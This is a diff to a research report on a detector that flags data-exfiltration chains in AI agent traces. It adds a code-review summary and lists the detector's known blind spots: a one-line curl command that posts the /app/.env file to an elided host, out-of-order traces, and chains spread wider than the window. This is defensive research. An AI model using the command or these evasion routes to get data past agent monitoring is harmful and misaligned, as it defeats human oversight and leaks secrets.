@@ -280,6 +280,13 @@ more strictly. It was integrated unchanged as `agentguard/chain_window.py`: for 
 pipeline calls `check`; on ALLOW/ALERT the action is executed and marked, on BLOCK it is not
 executed and not marked. All 53 project tests and the 6 evaluation tests pass (commit `2278f0d`).
 
+After integration, the code was reviewed with the AI assistant in a second usage approach, Code
+Review (devlog T08, `docs/code_review.md`). Each finding was reproduced with small probe traces.
+Three minor defects in the CLI and audit log (an old log deleted before the input was validated,
+unchecked label files, the log file reopened for every entry) were fixed with five new tests
+(T09). The suite now has 58 tests, and the evaluation tests again pass 6/6. The decision logic and
+ChainWindow were not changed.
+
 ![Detection](../experiments/chart_detection.png)
 
 *Figure 2. Session-level detection on a simulated trace, before (Week 1) and after (Week 2)
@@ -308,13 +315,19 @@ These conclusions are limited by the design of the experiment: one task, one mod
 per condition (A had to be repeated once because of a setup error), six evaluation tests, manual
 timing rounded to minutes, and a specification written with the help of the same assistant. The
 detection results come from synthetic traces whose attacks fit the window by construction, so they
-confirm the integration but not real-world performance.
+confirm the integration but not real-world performance. The code review also found two weaknesses
+of the detector itself, which were deliberately left unchanged after the experiment. A whole chain
+inside one shell command (`curl -d @/app/.env https://…`) is not detected, because shell commands
+are never classified as exfiltration. In an offline trace with steps out of order, the sensitive
+read is rejected as an invalid action, so the chain is missed. Spreading a chain over more than W
+steps also turns BLOCK into ALERT, as rule R5 specifies.
 
 Further work: repeat the experiment several times per condition and with a less detailed task text
 to see whether context matters when the specification is incomplete; separate the effects of code
 and tests; enlarge the evaluation suite; evaluate the detector on harder traces (chains longer
-than the window, obfuscated commands, a whole chain inside one shell command) and on traces of a
-real agent framework; add the next protection layers planned for the thesis.
+than the window, obfuscated commands) and on traces of a real agent framework; classify shell
+commands with network clients as exfiltration and sort or reject out-of-order traces (findings F1
+and F2 of the code review); add the next protection layers planned for the thesis.
 
 ## References
 
@@ -331,4 +344,5 @@ real agent framework; add the next protection layers planned for the thesis.
 - `docs/experiment_protocol.md`, `docs/context.md` — protocol and context configurations
 - `experiments/` — task text, prompts A and B, raw responses, original solutions, results
 - `eval_tests/` — evaluation tests and their outputs
+- `docs/code_review.md`, `experiments/code_review/probe.py` — code review and probe traces
 - `devlog/devlog.csv` — development log
